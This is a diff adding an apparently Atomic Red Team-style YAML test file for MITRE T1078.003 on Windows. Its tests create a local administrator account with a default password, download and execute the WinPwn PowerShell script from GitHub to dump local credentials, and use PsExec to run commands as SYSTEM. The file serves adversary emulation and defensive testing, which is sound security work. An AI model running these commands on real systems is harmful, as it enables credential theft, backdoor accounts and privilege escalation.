@@ -1,0 +1,52 @@
+technique_id: T1078.003
+name: 'Valid Accounts: Local Accounts'
+platform: windows
+tests:
+- name: Create local account with admin privileges
+  description: After execution the new account will be active and added to the Administrators
+    group
+  command: 'net user art-test /add
+
+    net user art-test #{password}
+
+    net localgroup administrators art-test /add'
+  cleanup: 'net localgroup administrators art-test /delete >nul 2>&1
+
+    net user art-test /delete >nul 2>&1'
+  input_arguments:
+    password:
+      description: Password for art-test user
+      type: string
+      default: -4RTisCool!-321
+- name: WinPwn - Loot local Credentials - powerhell kittie
+  description: Loot local Credentials - powerhell kittie technique via function of
+    WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    obfuskittiedump -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - Safetykatz
+  description: Loot local Credentials - Safetykatz technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    safedump -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: Use PsExec to elevate to NT Authority\SYSTEM account
+  description: 'PsExec is a powerful tool most known for its remote management capability.
+    However, it can also be used to run processes as the local system account.
+
+
+    The local system account is a default windows account which has unrestricted access
+    to all system resources.
+
+
+    Upon successful execution, PsExec.exe will spawn a command prompt which will run
+    ''whoami'' as the local system account and then exit.'
+  command: '"PathToAtomicsFolder\..\ExternalPayloads\PsExec.exe" -accepteula -s %COMSPEC%
+    /c whoami
+
+    '
+  cleanup: ''
+  input_arguments: {}
